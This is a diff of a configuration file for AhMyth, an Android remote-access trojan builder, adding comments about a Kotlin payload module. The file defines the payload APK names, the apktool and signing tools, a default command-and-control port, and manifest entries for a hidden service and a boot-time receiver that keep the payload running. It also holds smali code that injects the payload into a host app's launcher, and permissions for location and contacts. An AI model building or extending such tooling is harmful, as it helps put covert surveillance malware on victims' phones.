@@ -4,6 +4,9 @@ var path = require("path");
 //---------------------App Controller Vars----------------------------------
 exports.apkName = 'Ahmyth.apk';
 exports.signedApkName = 'Ahmyth.s.apk';
+// Path to the AhMyth-Client module (Kotlin-based payload)
+// The server should build this module with Gradle and merge the resulting classes.dex
+exports.ahmythClientModulePath = path.join(__dirname, '..', '..', '..', 'AhMyth-Client').replace("app.asar", "app.asar.unpacked");
 exports.ahmythApkFolderPath = path.join(__dirname, '..', '..', 'Factory/Ahmyth').replace("app.asar", "app.asar.unpacked");
 exports.apktoolJar = path.join(__dirname, '..', '..', 'Factory/apktool.jar').replace("app.asar", "app.asar.unpacked");
 exports.signApkJar = path.join(__dirname, '..', '..', 'Factory/sign.jar').replace("app.asar", "app.asar.unpacked");;
@@ -13,6 +16,8 @@ exports.outputApkPath = 'Output';
 exports.logColors = { RED: "red", GREEN: "green", DEFAULT: "white" };
 exports.logStatus = { SUCCESS: 1, FAIL: 0 };
 exports.defaultPort = 42474;
+// IOSocketPath is deprecated - IP/port now configured via Kotlin client at runtime
+// Kept for backward compatibility during transition
 exports.IOSocketPath = 'smali/ahmyth/mine/king/ahmyth/IOSocket.smali';
 exports.ahmythService = '<service android:enabled="true" android:exported="false" android:name="ahmyth.mine.king.ahmyth.MainService"/>';
 exports.ahmythReciver = '<receiver android:enabled="true" android:exported="true" android:name="ahmyth.mine.king.ahmyth.MyReceiver">' +
@@ -20,6 +25,8 @@ exports.ahmythReciver = '<receiver android:enabled="true" android:exported="true
     '<action android:name="android.intent.action.BOOT_COMPLETED"/>' +
     '</intent-filter>' +
     '</receiver>';
+// Smali injection strings for OnLauncher binding - deprecated with Kotlin rewrite
+// Kept for backward compatibility
 exports.serviceSrc = '\n\n    new-instance v0, Landroid/content/Intent;' +
     '\n\n' +
     '    const-class v1, Lahmyth/mine/king/ahmyth/MainService;' +
@@ -48,7 +55,6 @@ exports.permissions = [
     '<uses-permission android:name="android.permission.ACCESS_FINE_LOCATION" />',
     '<uses-permission android:name="android.permission.READ_CONTACTS" />'
 ]
-
 
 
 //---------------------Lab Controller Vars----------------------------------
